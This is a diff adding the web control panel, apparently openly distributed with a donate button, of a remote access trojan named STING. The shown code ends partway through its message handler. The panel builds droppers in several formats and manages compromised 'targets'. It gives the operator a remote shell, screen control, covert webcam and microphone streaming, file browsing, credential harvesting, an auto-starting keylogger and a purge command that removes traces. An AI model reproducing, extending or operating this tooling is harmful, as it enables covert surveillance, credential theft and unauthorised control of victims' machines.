@@ -1,0 +1,772 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>STING LIVE</title>
+<style>
+:root{
+  --bg:#05060c;--panel:#0a0d1a;--panel2:#101430;--line:#1b2244;--line2:#2b3570;
+  --txt:#c8d3ff;--dim:#6d79a8;--blue:#3b82f6;--blue2:#60a5fa;--pur:#a855f7;--pur2:#c084fc;
+  --cyan:#22d3ee;--acc:#39ff9a;--warn:#ffb86b;--bad:#ff5d7a;
+}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{
+  margin:0;display:flex;flex-direction:column;overflow:hidden;color:var(--txt);
+  font:13px/1.5 "JetBrains Mono","Cascadia Code",Consolas,monospace;
+  background:
+    radial-gradient(1100px 560px at 12% -12%,rgba(59,130,246,.16),transparent 62%),
+    radial-gradient(900px 520px at 96% 112%,rgba(168,85,247,.17),transparent 62%),
+    linear-gradient(180deg,#05060c,#080a16 55%,#04050a);
+}
+body::before{
+  content:"";position:fixed;inset:0;pointer-events:none;z-index:0;
+  background-image:
+    linear-gradient(rgba(96,165,250,.055) 1px,transparent 1px),
+    linear-gradient(90deg,rgba(168,85,247,.055) 1px,transparent 1px);
+  background-size:46px 46px;
+  -webkit-mask-image:radial-gradient(circle at 50% 38%,#000 35%,transparent 88%);
+  mask-image:radial-gradient(circle at 50% 38%,#000 35%,transparent 88%);
+}
+body::after{
+  content:"";position:fixed;inset:0;pointer-events:none;z-index:9999;opacity:.28;
+  background:repeating-linear-gradient(0deg,rgba(0,0,0,.3) 0 1px,transparent 1px 3px);
+  animation:drift 9s linear infinite;
+}
+@keyframes drift{to{background-position:0 60px}}
+::selection{background:rgba(168,85,247,.4);color:#fff}
+::-webkit-scrollbar{width:9px;height:9px}
+::-webkit-scrollbar-track{background:#06070f}
+::-webkit-scrollbar-thumb{background:linear-gradient(var(--blue),var(--pur))}
+
+#top{
+  position:relative;z-index:2;display:flex;align-items:center;gap:9px;padding:9px 14px;
+  background:linear-gradient(180deg,rgba(16,20,48,.95),rgba(8,10,20,.92));
+  border-bottom:1px solid var(--line2);
+  box-shadow:0 1px 0 rgba(96,165,250,.22),0 8px 26px -14px rgba(168,85,247,.6);
+}
+#top b{
+  font-size:15px;letter-spacing:7px;font-weight:700;
+  background:linear-gradient(90deg,var(--blue2),var(--pur2));
+  -webkit-background-clip:text;background-clip:text;color:transparent;
+  filter:drop-shadow(0 0 10px rgba(96,165,250,.5));
+}
+#top .sp{flex:1}
+#stat{color:var(--dim);letter-spacing:1px;text-transform:uppercase;font-size:11px}
+#stat.ok{color:var(--acc);text-shadow:0 0 10px rgba(57,255,154,.7)}
+#stat.warn{color:var(--warn);animation:blink 1.1s steps(2) infinite}
+#stat.bad{color:var(--bad)}
+@keyframes blink{50%{opacity:.35}}
+
+button,.btn{
+  font:inherit;color:var(--txt);cursor:pointer;padding:4px 11px;border-radius:0;text-decoration:none;
+  background:linear-gradient(180deg,rgba(59,130,246,.16),rgba(168,85,247,.1));
+  border:1px solid var(--line2);display:inline-block;
+  clip-path:polygon(7px 0,100% 0,100% calc(100% - 7px),calc(100% - 7px) 100%,0 100%,0 7px);
+  transition:border-color .15s,box-shadow .15s,color .15s,transform .06s;
+}
+button:hover,.btn:hover{border-color:var(--blue2);color:#fff;box-shadow:0 0 16px rgba(59,130,246,.5),inset 0 0 20px rgba(168,85,247,.18)}
+button:active{transform:translateY(1px)}
+button.on{border-color:var(--acc);color:var(--acc);box-shadow:0 0 14px rgba(57,255,154,.4)}
+#donate{
+  border-color:#c084fc;color:#f5e6ff;font-weight:700;letter-spacing:1.2px;
+  background:linear-gradient(90deg,rgba(168,85,247,.55),rgba(59,130,246,.55));
+  box-shadow:0 0 18px rgba(168,85,247,.45);animation:donp 3s ease-in-out infinite;
+}
+@keyframes donp{50%{box-shadow:0 0 30px rgba(192,132,252,.75)}}
+#donate:hover{filter:brightness(1.2);color:#fff}
+
+#wrap{position:relative;z-index:1;flex:1;min-height:0;display:flex}
+#side{
+  width:246px;flex:none;display:flex;flex-direction:column;min-height:0;
+  background:linear-gradient(180deg,rgba(10,13,26,.9),rgba(6,8,16,.94));
+  border-right:1px solid var(--line);
+}
+#filter{margin:8px;flex:none}
+#list{flex:1;min-height:0;overflow:auto}
+.t{position:relative;padding:7px 12px;border-bottom:1px solid rgba(27,34,68,.6);cursor:pointer;transition:background .12s}
+.t:hover{background:rgba(59,130,246,.09)}
+.t.sel{background:linear-gradient(90deg,rgba(59,130,246,.2),rgba(168,85,247,.08))}
+.t.sel::before{content:"";position:absolute;left:0;top:0;bottom:0;width:2px;background:linear-gradient(var(--blue2),var(--pur2));box-shadow:0 0 12px var(--blue2)}
+.t small{display:block;color:var(--dim);font-size:11px;overflow:hidden;text-overflow:ellipsis}
+.dot{color:var(--acc);text-shadow:0 0 8px rgba(57,255,154,.8)}
+#empty{padding:16px 12px;color:var(--dim);font-size:12px;line-height:1.7}
+#empty code{color:var(--pur2)}
+
+#main{flex:1;min-width:0;display:flex;flex-direction:column}
+#tabs{display:flex;flex-wrap:wrap;gap:3px;padding:7px 9px;background:rgba(10,13,26,.72);border-bottom:1px solid var(--line)}
+#tabs button{font-size:11px;letter-spacing:1.6px;padding:4px 10px;background:transparent;border-color:transparent;color:var(--dim)}
+#tabs button:hover{color:var(--txt);background:rgba(59,130,246,.12)}
+#tabs button.on{color:#fff;border-color:var(--line2);background:linear-gradient(180deg,rgba(59,130,246,.28),rgba(168,85,247,.14));box-shadow:0 0 18px rgba(96,165,250,.3)}
+
+#body{flex:1;min-height:0;overflow:auto;padding:12px;position:relative}
+.pane{display:none;height:100%}
+.pane.on{display:block}
+pre{margin:0;height:100%;overflow:auto;white-space:pre-wrap;word-break:break-all;color:#b9c7ff;text-shadow:0 0 8px rgba(96,165,250,.16)}
+#consoleIn{width:100%;margin-top:8px}
+
+#bar{display:flex;flex-wrap:wrap;gap:7px;align-items:center;margin-bottom:9px}
+input,select,textarea{
+  background:rgba(4,6,14,.92);color:var(--txt);font:inherit;padding:4px 8px;
+  border:1px solid var(--line2);outline:none;border-radius:0;
+}
+input:focus,select:focus,textarea:focus{border-color:var(--pur2);box-shadow:0 0 14px rgba(168,85,247,.45)}
+textarea{resize:vertical}
+input[type=range]{-webkit-appearance:none;height:4px;padding:0;background:#1b2244;border:0}
+input[type=range]::-webkit-slider-thumb{-webkit-appearance:none;width:12px;height:12px;border-radius:0;background:linear-gradient(var(--blue2),var(--pur2));cursor:pointer;box-shadow:0 0 10px var(--pur2)}
+
+#scr,#cam{max-width:100%;border:1px solid var(--line2);background:#000;box-shadow:0 0 26px -6px rgba(96,165,250,.45)}
+#scr{cursor:crosshair}
+
+table{width:100%;border-collapse:collapse;font-size:12px}
+td{padding:3px 7px;border-bottom:1px solid rgba(27,34,68,.55)}
+td.r{text-align:right;color:var(--dim)}
+tr:hover td{background:rgba(59,130,246,.06)}
+a{color:var(--blue2);cursor:pointer;text-decoration:none}
+a:hover{color:#fff;text-shadow:0 0 10px var(--blue2)}
+.k{color:var(--dim)}
+
+#keys{
+  height:calc(100% - 46px);overflow:auto;padding:11px 13px;white-space:pre-wrap;word-break:break-word;
+  background:rgba(3,5,12,.9);border:1px solid var(--line2);color:#d6e2ff;font-size:13px;line-height:1.6;
+  box-shadow:inset 0 0 30px rgba(96,165,250,.09);
+}
+#keys:empty::before{content:"keylog is empty - press START (or tick AUTO) then type on the target";color:var(--dim)}
+#hint{display:none;position:absolute;left:0;right:0;top:38%;text-align:center;color:var(--dim);font-size:12px;letter-spacing:1px;pointer-events:none}
+#hint b{color:var(--pur2)}
+
+#audWrap{
+  position:relative;border:1px solid var(--line2);background:linear-gradient(180deg,rgba(3,5,12,.95),rgba(8,10,24,.95));
+  box-shadow:inset 0 0 40px rgba(96,165,250,.1);padding:10px;
+}
+#audViz{display:block;width:100%;height:110px;background:rgba(2,4,10,.9);border:1px solid var(--line);}
+#audMeta{display:flex;justify-content:space-between;margin-top:8px;font-size:11px;color:var(--dim);letter-spacing:1px}
+#audLed{display:inline-block;width:8px;height:8px;border-radius:50%;background:#2a3566;margin-right:6px;vertical-align:middle}
+#audLed.live{background:var(--acc);box-shadow:0 0 12px var(--acc);animation:blink 1.4s steps(2) infinite}
+#audLed.err{background:var(--bad);box-shadow:0 0 12px var(--bad)}
+#audOn.on,#audMute.on{border-color:var(--acc);color:var(--acc)}
+
+#err{display:none;position:fixed;left:0;right:0;bottom:0;z-index:10000;padding:7px 12px;background:rgba(60,8,20,.96);border-top:1px solid var(--bad);color:#ffd0da;font-size:12px}
+#toast{position:fixed;right:14px;bottom:44px;z-index:10000;display:flex;flex-direction:column;gap:6px}
+#toast div{padding:6px 12px;background:rgba(12,16,34,.97);border:1px solid var(--line2);border-left:2px solid var(--acc);color:var(--txt);font-size:12px;box-shadow:0 0 18px rgba(96,165,250,.35)}
+</style></head><body>
+
+<div id="top">
+  <b>STING</b><span id="stat">disconnected</span><span class="sp"></span>
+  <a class="btn" id="donate" href="https://buy.stripe.com/cNi5kD3wE9Vlb6CbqG4ko00" target="_blank" rel="noopener">DONATE</a>
+  <button onclick="gen('bat')">.BAT</button>
+  <button onclick="gen('ps1')">.PS1</button>
+  <button onclick="gen('hta')">.HTA</button>
+  <button onclick="gen('sh')">.SH</button>
+  <button onclick="gen('url')">URL</button>
+  <button onclick="gen('exe')">EXE</button>
+  <button onclick="window.open('/settings','_blank')">SETTINGS</button>
+</div>
+
+<div id="wrap">
+  <div id="side">
+    <input id="filter" placeholder="filter targets...">
+    <div id="list"></div>
+    <div id="empty">
+      no targets<br><br>
+      click <code>.EXE</code> to build a payload,<br>
+      or <code>.URL</code> / <code>.BAT</code> for a quick drop,<br>
+      then run it on the target.
+    </div>
+  </div>
+  <div id="main">
+    <div id="tabs">
+      <button data-p="console" class="on">CONSOLE</button>
+      <button data-p="screen">SCREEN</button>
+      <button data-p="cam">WEBCAM</button>
+      <button data-p="audio">AUDIO</button>
+      <button data-p="files">FILES</button>
+      <button data-p="creds">CREDS</button>
+      <button data-p="keys">KEYS</button>
+      <button data-p="print">PRINT</button>
+      <button data-p="sys">SYS</button>
+    </div>
+    <div id="body">
+      <div id="hint">select a target on the left <b>to use this pane</b></div>
+
+      <div class="pane on" id="p-console"><pre id="out"></pre><input id="consoleIn" placeholder="command..." autocomplete="off"></div>
+
+      <div class="pane" id="p-screen">
+        <div id="bar">
+          <button id="scrOn">START</button><button id="scrOff">STOP</button>
+          <span id="fps" class="k"></span>
+          <label class="k"><input type="checkbox" id="kbOn"> forward keys</label>
+          <input id="typeIn" placeholder="type text here..." autocomplete="off" style="width:180px">
+          <span class="k">click / drag / wheel on image = control</span>
+        </div>
+        <img id="scr" draggable="false" alt="">
+      </div>
+
+      <div class="pane" id="p-cam">
+        <div id="bar">
+          <select id="camDev" style="flex:1"></select>
+          <button id="camRef">REFRESH</button><button id="camOn">START</button><button id="camOff">STOP</button>
+          <span id="camStat" class="k"></span>
+        </div>
+        <img id="cam" alt="">
+      </div>
+
+      <div class="pane" id="p-audio">
+        <div id="bar">
+          <select id="audDev" style="flex:1"></select>
+          <button id="audRef">REFRESH</button>
+          <button id="audOn">LISTEN</button>
+          <button id="audOff">STOP</button>
+          <button id="audMute">MUTE</button>
+          <label class="k">gain <input id="audGain" type="range" min="0" max="250" value="110" style="width:96px;vertical-align:middle"></label>
+          <span id="audStat" class="k">idle</span>
+        </div>
+        <div id="audWrap">
+          <canvas id="audViz" width="1200" height="110"></canvas>
+          <div id="audMeta">
+            <span><i id="audLed"></i><span id="audSrc">no source</span></span>
+            <span id="audRate">48.0 kHz mono s16</span>
+          </div>
+        </div>
+        <div class="k" style="margin-top:8px;font-size:11px">
+          system sound needs a <b>virtual-audio-capturer</b> device (screen-capture-recorder); pick a mic device for the microphone
+        </div>
+      </div>
+
+      <div class="pane" id="p-files">
+        <div id="bar"><input id="fpath" value="C:\\" style="flex:1"><button id="fgo">GO</button><button id="fup">UP</button></div>
+        <table id="ftab"></table>
+      </div>
+
+      <div class="pane" id="p-creds">
+        <div id="bar">
+          <button id="crGo">HARVEST</button>
+          <button id="crCopy">COPY ALL</button>
+          <button id="crSave">SAVE</button>
+          <span id="crStat" class="k"></span>
+        </div>
+        <table id="crtab"></table>
+      </div>
+
+      <div class="pane" id="p-keys">
+        <div id="bar">
+          <button id="kOn">START</button><button id="kOff">STOP</button>
+          <button id="kClr">CLEAR</button><button id="kCopy">COPY</button><button id="kSave">SAVE</button>
+          <label class="k"><input type="checkbox" id="kAuto"> auto on connect</label>
+          <span id="kStat" class="k"></span>
+        </div>
+        <div id="keys"></div>
+      </div>
+
+      <div class="pane" id="p-print">
+        <div id="bar">
+          <select id="prn" style="flex:1"></select>
+          <button id="prnRef">REFRESH</button>
+          <span id="prnStat" class="k"></span>
+        </div>
+        <textarea id="prnTxt" style="width:100%;height:180px;margin-bottom:6px" placeholder="text to send to the printer..."></textarea>
+        <div id="bar">
+          <button id="prnGo">PRINT TEXT</button>
+          <input id="prnPath" placeholder="file path on target (pdf/doc/txt/img)" style="flex:1">
+          <button id="prnFile">PRINT FILE</button>
+        </div>
+      </div>
+
+      <div class="pane" id="p-sys">
+        <div id="bar">
+          <button id="sysRef">REFRESH</button>
+          <button id="sysCopy">COPY</button>
+          <button id="sysKill" style="border-color:#ffb86b;color:#ffb86b">KILL</button>
+          <button id="sysPurge" style="border-color:#ff5d7a;color:#ff5d7a">PURGE</button>
+          <span id="sysStat" class="k"></span>
+        </div>
+        <pre id="sys"></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div id="err"></div>
+<div id="toast"></div>
+
+<script>
+const $ = (s) => document.querySelector(s);
+let cur = null, ws = null, frames = 0, t0 = 0, hide = false,
+    moveT = 0, store = {}, creds = [], filter = '', retry = 0, kauto = localStorage.getItem('kauto') === '1';
+
+let ac = null, ag = null, an = null, nextT = 0, muted = false, vizOn = false, vizBuf = null;
+
+function showErr(m) { const e = $('#err'); e.textContent = m; e.style.display = 'block'; }
+function clearErr() { $('#err').style.display = 'none'; }
+window.onerror = (m, s, l) => { showErr('JS error: ' + m + ' (line ' + l + ')'); return false; };
+window.addEventListener('unhandledrejection', (e) => showErr('Promise: ' + (e.reason && e.reason.message || e.reason)));
+
+function toast(m) {
+  const d = document.createElement('div');
+  d.textContent = m;
+  $('#toast').appendChild(d);
+  setTimeout(() => d.remove(), 2600);
+}
+function setStat(t, c) { const s = $('#stat'); s.textContent = t; s.className = c || ''; }
+
+function tx(o) {
+  if (ws && ws.readyState === 1) { ws.send(JSON.stringify(o)); return true; }
+  toast('not connected');
+  return false;
+}
+
+function gen(k) {
+  if (k === 'exe') { toast('building exe...'); return (location.href = '/gen/exe'); }
+  fetch('/gen/' + k).then((r) => r.text()).then((t) => {
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(new Blob([t]));
+    a.download = k === 'url' ? 'url.txt' : 'payload.' + k;
+    a.click();
+    toast('saved payload.' + k);
+  }).catch((e) => showErr('gen ' + k + ': ' + e.message));
+}
+
+function conn() {
+  setStat(retry ? 'retrying' : 'connecting', 'warn');
+  try { ws = new WebSocket('ws://' + location.host + '/panel'); }
+  catch (e) { setStat('offline', 'bad'); showErr('socket: ' + e.message); return setTimeout(conn, 2000); }
+  ws.onopen = () => { retry = 0; clearErr(); setStat('linked', 'ok'); };
+  ws.onerror = () => setStat('no server?', 'bad');
+  ws.onclose = () => {
+    retry++;
+    setStat('retrying', 'warn');
+    showErr('socket closed - is server.js running? (retry ' + retry + ')');
+    setTimeout(conn, 1500);
+  };
+  ws.onmessage = (e) => { let m; try { m = JSON.parse(e.data); } catch { return; } onMsg(m); };
+}
+
+function paint() {
+  const list = $('#list');
+  list.innerHTML = '';
+  let n = 0;
+  for (const [id, t] of Object.entries(store)) {
+    const hay = ((t.info && (t.info.host + ' ' + t.info.user + ' ' + t.info.ip)) || '') + ' ' + id;
+    if (filter && !hay.toLowerCase().includes(filter)) continue;
+    n++;
+    const d = document.createElement('div');
+    d.className = 't' + (id === cur ? ' sel' : '');
+    const info = t.info || {};
+    d.innerHTML = '<span class="dot">' + (t.live ? '\u25CF' : '\u25CB') + '</span> ' +
+      (info.host || id) + '<small>' + (info.user || '') + ' @ ' + (info.ip || '') + '</small>';
+    d.onclick = () => select(id);
+    list.appendChild(d);
+  }
+  $('#empty').style.display = n ? 'none' : 'block';
+  $('#hint').style.display = cur ? 'none' : 'block';
+  $('#empty').innerHTML = Object.keys(store).length
+    ? 'no match for "' + filter + '"'
+    : 'no targets<br><br>click <code>.EXE</code> to build a payload,<br>or <code>.URL</code> / <code>.BAT</code> for a quick drop,<br>then run it on the target.';
+}
+
+$('#filter').oninput = (e) => { filter = e.target.value.toLowerCase(); paint(); };
+document.addEventListener('keydown', (e) => {
+  if (e.key === '/' && document.activeElement.tagName !== 'INPUT' && document.activeElement.tagName !== 'TEXTAREA') {
+    e.preventDefault(); $('#filter').focus();
+  }
+});
+
+$('#kAuto').checked = kauto;
+$('#kAuto').onchange = (e) => {
+  kauto = e.target.checked;
+  localStorage.setItem('kauto', kauto ? '1' : '0');
+  if (kauto && cur) { tx({ t: 'start', d: { id: cur, ch: 'keys' } }); $('#kStat').textContent = 'live'; }
+  else if (cur) tx({ t: 'stop', d: { id: cur, ch: 'keys' } });
+};
+
+function select(id) {
+  cur = id;
+  paint();
+  tx({ t: 'sub', d: { id } });
+  for (const s of ['out', 'keys', 'sys']) $('#' + s).textContent = '';
+  for (const s of ['crtab', 'ftab', 'camDev', 'prn', 'audDev']) $('#' + s).innerHTML = '';
+  creds = [];
+  tx({ t: 'camdev', d: { id } });
+  tx({ t: 'audiodev', d: { id } });
+  tx({ t: 'printers', d: { id } });
+  $('#consoleIn').focus();
+  if (kauto) { tx({ t: 'start', d: { id, ch: 'keys' } }); $('#kStat').textContent = 'live'; }
+}
+
+function pane(p) {
+  for (const b of document.querySelectorAll('#tabs button')) b.classList.toggle('on', b.dataset.p === p);
+  for (const e of document.querySelectorAll('.pane')) e.classList.toggle('on', e.id === 'p-' + p);
+  if (p === 'keys') $('#keys').scrollTop = $('#keys').scrollHeight;
+  if (!cur) return;
+  if (p === 'cam') tx({ t: 'camdev', d: { id: cur } });
+  if (p === 'audio') tx({ t: 'audiodev', d: { id: cur } });
+  if (p === 'print') tx({ t: 'printers', d: { id: cur } });
+}
+
+$('#consoleIn').onkeydown = (e) => {
+  if (e.key !== 'Enter') return;
+  if (!cur) return toast('select a target first');
+  const line = e.target.value;
+  e.target.value = '';
+  $('#out').textContent += 'PS> ' + line + '\n';
+  tx({ t: 'cmd', d: { id: cur, line } });
+};
+
+function inp(d) { if (cur) tx({ t: 'input', d: Object.assign({ id: cur }, d) }); }
+function frac(e) { const r = $('#scr').getBoundingClientRect(); return { x: (e.clientX - r.left) / r.width, y: (e.clientY - r.top) / r.height }; }
+const MB = (b) => (b === 2 ? 2 : b === 1 ? 3 : 1);
+
+$('#scr').addEventListener('mousemove', (e) => {
+  if (!cur) return;
+  const now = Date.now();
+  if (now - moveT < 25) return;
+  moveT = now;
+  const f = frac(e);
+  inp({ a: 'move', x: f.x, y: f.y });
+});
+$('#scr').addEventListener('mousedown', (e) => {
+  if (!cur) return;
+  e.preventDefault();
+  const f = frac(e);
+  inp({ a: 'move', x: f.x, y: f.y });
+  inp({ a: 'btn', b: MB(e.button), down: true });
+});
+$('#scr').addEventListener('mouseup', (e) => { if (cur) inp({ a: 'btn', b: MB(e.button), down: false }); });
+$('#scr').addEventListener('contextmenu', (e) => e.preventDefault());
+$('#scr').addEventListener('wheel', (e) => { e.preventDefault(); inp({ a: 'wheel', d: e.deltaY < 0 ? 1 : -1 }); }, { passive: false });
+
+document.addEventListener('keydown', (e) => {
+  if (!$('#kbOn').checked || !cur) return;
+  const a = document.activeElement;
+  if (a.tagName === 'INPUT' || a.tagName === 'TEXTAREA' || a.tagName === 'SELECT') return;
+  e.preventDefault();
+  inp({ a: 'key', vk: e.keyCode, down: true });
+});
+document.addEventListener('keyup', (e) => {
+  if (!$('#kbOn').checked || !cur) return;
+  const a = document.activeElement;
+  if (a.tagName === 'INPUT' || a.tagName === 'TEXTAREA' || a.tagName === 'SELECT') return;
+  e.preventDefault();
+  inp({ a: 'key', vk: e.keyCode, down: false });
+});
+$('#typeIn').addEventListener('input', (e) => { if (e.data) inp({ a: 'text', t: e.data }); });
+$('#typeIn').addEventListener('keydown', (e) => {
+  if (e.key === 'Enter' || e.key === 'Backspace' || e.key === 'Tab') {
+    e.preventDefault();
+    const vk = e.key === 'Enter' ? 13 : e.key === 'Tab' ? 9 : 8;
+    inp({ a: 'key', vk, down: true });
+    inp({ a: 'key', vk, down: false });
+  }
+});
+
+/* ---------- audio ---------- */
+function audioInit() {
+  if (ac) return;
+  ac = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: 48000, latencyHint: 'interactive' });
+  ag = ac.createGain();
+  ag.gain.value = muted ? 0 : +$('#audGain').value / 100;
+  an = ac.createAnalyser();
+  an.fftSize = 1024;
+  an.smoothingTimeConstant = 0.75;
+  ag.connect(an);
+  an.connect(ac.destination);
+  vizBuf = new Uint8Array(an.frequencyBinCount);
+  drawViz();
+}
+
+function drawViz() {
+  if (!vizOn) return;
+  requestAnimationFrame(drawViz);
+  const c = $('#audViz');
+  if (c.width !== c.clientWidth) { c.width = c.clientWidth; c.height = c.clientHeight || 110; }
+  const g = c.getContext('2d');
+  const W = c.width, H = c.height;
+  g.clearRect(0, 0, W, H);
+  g.fillStyle = 'rgba(2,4,10,.9)';
+  g.fillRect(0, 0, W, H);
+
+  if (!an) return;
+  an.getByteFrequencyData(vizBuf);
+  const bars = 96, step = Math.floor(vizBuf.length / bars);
+  const bw = W / bars;
+
+  for (let i = 0; i < bars; i++) {
+    let v = 0;
+    for (let j = 0; j < step; j++) v = Math.max(v, vizBuf[i * step + j]);
+    const h = Math.max(2, (v / 255) * (H - 14));
+    const x = i * bw;
+    const grad = g.createLinearGradient(0, H, 0, H - h);
+    grad.addColorStop(0, 'rgba(59,130,246,.95)');
+    grad.addColorStop(.55, 'rgba(168,85,247,.95)');
+    grad.addColorStop(1, 'rgba(34,211,238,.95)');
+    g.fillStyle = grad;
+    g.fillRect(x + 1, H - h - 4, bw - 2, h);
+    g.fillStyle = 'rgba(192,132,252,.85)';
+    g.fillRect(x + 1, H - h - 4, bw - 2, 1.5);
+  }
+
+  g.strokeStyle = 'rgba(96,165,250,.18)';
+  g.beginPath();
+  for (let x = 0; x < W; x += 46) { g.moveTo(x, 0); g.lineTo(x, H); }
+  g.stroke();
+}
+
+function audioPush(b64, rate) {
+  if (!ac) return;
+  const bin = atob(b64);
+  const n = bin.length >> 1;
+  if (!n) return;
+  const i16 = new Int16Array(n);
+  for (let i = 0; i < n; i++) i16[i] = (bin.charCodeAt(2 * i) | (bin.charCodeAt(2 * i + 1) << 8)) << 16 >> 16;
+  const buf = ac.createBuffer(1, n, rate || 48000);
+  const ch = buf.getChannelData(0);
+  for (let i = 0; i < n; i++) ch[i] = i16[i] / 32768;
+  const src = ac.createBufferSource();
+  src.buffer = buf;
+  src.connect(ag);
+  if (nextT < ac.currentTime || nextT > ac.currentTime + 1.2) nextT = ac.currentTime + 0.05;
+  src.start(nextT);
+  nextT += buf.duration;
+}
+
+function audioStopLocal() {
+  vizOn = false;
+  nextT = 0;
+  $('#audLed').className = '';
+  $('#audStat').textContent = 'stopped';
+  $('#audOn').classList.remove('on');
+  const c = $('#audViz');
+  const g = c.getContext('2d');
+  g.clearRect(0, 0, c.width, c.height);
+  if (ac && ac.state === 'suspended') ac.resume().catch(() => {});
+}
+
+$('#audOn').onclick = () => {
+  if (!cur) return toast('select a target first');
+  audioInit();
+  if (ac.state === 'suspended') ac.resume().catch(() => {});
+  nextT = 0;
+  vizOn = true;
+  drawViz();
+  $('#audOn').classList.add('on');
+  $('#audStat').textContent = 'listening';
+  $('#audSrc').textContent = $('#audDev').value || 'default device';
+  $('#audLed').className = 'live';
+  tx({ t: 'start', d: { id: cur, ch: 'audio', dev: $('#audDev').value, rate: 48000 } });
+};
+
+$('#audOff').onclick = () => {
+  if (cur) tx({ t: 'stop', d: { id: cur, ch: 'audio' } });
+  audioStopLocal();
+};
+
+$('#audMute').onclick = () => {
+  muted = !muted;
+  $('#audMute').classList.toggle('on', muted);
+  $('#audMute').textContent = muted ? 'UNMUTE' : 'MUTE';
+  if (ag) ag.gain.value = muted ? 0 : +$('#audGain').value / 100;
+};
+
+$('#audGain').oninput = (e) => {
+  if (ag && !muted) ag.gain.value = +e.target.value / 100;
+};
+
+$('#audRef').onclick = () => { if (cur) tx({ t: 'audiodev', d: { id: cur } }); };
+
+/* ---------- rest ---------- */
+$('#scrOn').onclick = () => cur && tx({ t: 'start', d: { id: cur, ch: 'screen', fps: 4, width: 1280 } });
+$('#scrOff').onclick = () => cur && tx({ t: 'stop', d: { id: cur, ch: 'screen' } });
+$('#fgo').onclick = () => cur && tx({ t: 'ls', d: { id: cur, path: $('#fpath').value } });
+$('#fup').onclick = () => {
+  if (!cur) return;
+  const p = $('#fpath').value.replace(/[\\/]+$/, '').split(/[\\/]/);
+  p.pop();
+  tx({ t: 'ls', d: { id: cur, path: p.join('\\') || 'C:\\' } });
+};
+
+$('#camRef').onclick = () => cur && tx({ t: 'camdev', d: { id: cur } });
+$('#camOn').onclick = () => {
+  if (!cur) return;
+  $('#camStat').textContent = 'starting...';
+  tx({ t: 'start', d: { id: cur, ch: 'cam', dev: $('#camDev').value, fps: 15, width: 640 } });
+};
+$('#camOff').onclick = () => { if (cur) { $('#camStat').textContent = ''; tx({ t: 'stop', d: { id: cur, ch: 'cam' } }); } };
+
+$('#kOn').onclick = () => {
+  if (!cur) return toast('select a target first');
+  $('#keys').textContent = '';
+  $('#kStat').textContent = 'live';
+  tx({ t: 'start', d: { id: cur, ch: 'keys' } });
+};
+$('#kOff').onclick = () => { if (cur) { $('#kStat').textContent = ''; tx({ t: 'stop', d: { id: cur, ch: 'keys' } }); } };
+$('#kClr').onclick = () => { $('#keys').textContent = ''; };
+$('#kCopy').onclick = () => {
+  navigator.clipboard.writeText($('#keys').textContent).then(() => toast('keylog copied')).catch(() => {});
+};
+$('#kSave').onclick = () => {
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(new Blob([$('#keys').textContent], { type: 'text/plain' }));
+  a.download = 'keylog-' + (store[cur] ? store[cur].info.host || 'target' : 'target') + '.txt';
+  a.click();
+};
+
+$('#crGo').onclick = () => { if (cur) { $('#crStat').textContent = 'harvesting...'; tx({ t: 'creds', d: { id: cur } }); } };
+$('#crCopy').onclick = () => {
+  const t = creds.map((c) => c.type + ' | ' + c.user + ':' + c.pass + ' | ' + c.ref).join('\n');
+  navigator.clipboard.writeText(t).then(() => toast('copied ' + creds.length + ' lines')).catch(() => {});
+};
+$('#crSave').onclick = () => {
+  const t = creds.map((c) => c.type + ' | ' + c.user + ':' + c.pass + ' | ' + c.ref).join('\n');
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(new Blob([t], { type: 'text/plain' }));
+  a.download = 'creds.txt';
+  a.click();
+};
+
+$('#prnRef').onclick = () => cur && tx({ t: 'printers', d: { id: cur } });
+$('#prnGo').onclick = () => {
+  if (!cur) return;
+  $('#prnStat').textContent = 'sending...';
+  tx({ t: 'print', d: { id: cur, printer: $('#prn').value, txt: $('#prnTxt').value } });
+};
+$('#prnFile').onclick = () => {
+  if (!cur || !$('#prnPath').value) return;
+  $('#prnStat').textContent = 'sending...';
+  tx({ t: 'print', d: { id: cur, printer: $('#prn').value, mode: 'file', path: $('#prnPath').value } });
+};
+
+$('#sysRef').onclick = () => cur && tx({ t: 'sys', d: { id: cur } });
+$('#sysCopy').onclick = () => {
+  navigator.clipboard.writeText($('#sys').textContent).then(() => toast('sysinfo copied')).catch(() => {});
+};
+$('#sysKill').onclick = () => {
+  if (!cur) return toast('select a target first');
+  const h = store[cur] && store[cur].info.host || cur;
+  if (!confirm('Kill the agent on ' + h + '?\n\nRemoves the autostart entry and stops it. Files stay on disk.')) return;
+  tx({ t: 'kill', d: { id: cur, purge: false } });
+  $('#sysStat').textContent = 'killed';
+  toast('kill sent to ' + h);
+};
+$('#sysPurge').onclick = () => {
+  if (!cur) return toast('select a target first');
+  const h = store[cur] && store[cur].info.host || cur;
+  if (!confirm('PURGE ' + h + '?\n\nRemoves autostart AND deletes the dropped files. Nothing survives.')) return;
+  tx({ t: 'kill', d: { id: cur, purge: true } });
+  $('#sysStat').textContent = 'purged';
+  toast('purge sent to ' + h);
+};
+
+function onMsg(m) {
+  try {
+    if (m.t === 'targets') { store = {}; for (const t of m.d) store[t.id] = t; paint(); return; }
+    if (m.t === 'new') {
+      store[m.d.id] = { info: m.d.info || {}, live: true };
+      paint();
+      if (!cur) select(m.d.id);
+      return;
+    }
+    if (m.t === 'gone') { if (store[m.d.id]) store[m.d.id].live = false; paint(); return; }
+    if (m.id && cur && m.id !== cur) return;
+
+    if (m.t === 'screen' && m.d.img) {
+      if (hide) return;
+      $('#scr').src = 'data:image/jpeg;base64,' + m.d.img;
+      frames++;
+      if (!t0) t0 = Date.now();
+      if (Date.now() - t0 > 1000) { $('#fps').textContent = frames + ' fps'; frames = 0; t0 = Date.now(); }
+      return;
+    }
+    if (m.t === 'cam' && m.d.img) { if (hide) return; $('#cam').src = 'data:image/jpeg;base64,' + m.d.img; $('#camStat').textContent = 'live'; return; }
+    if (m.t === 'camdev') {
+      const s = $('#camDev');
+      const keep = s.value;
+      s.innerHTML = '';
+      for (const n of (m.d.list || [])) { const o = document.createElement('option'); o.value = n; o.textContent = n; s.appendChild(o); }
+      if (keep) s.value = keep;
+      if (!(m.d.list || []).length) s.innerHTML = '<option value="">no camera</option>';
+      return;
+    }
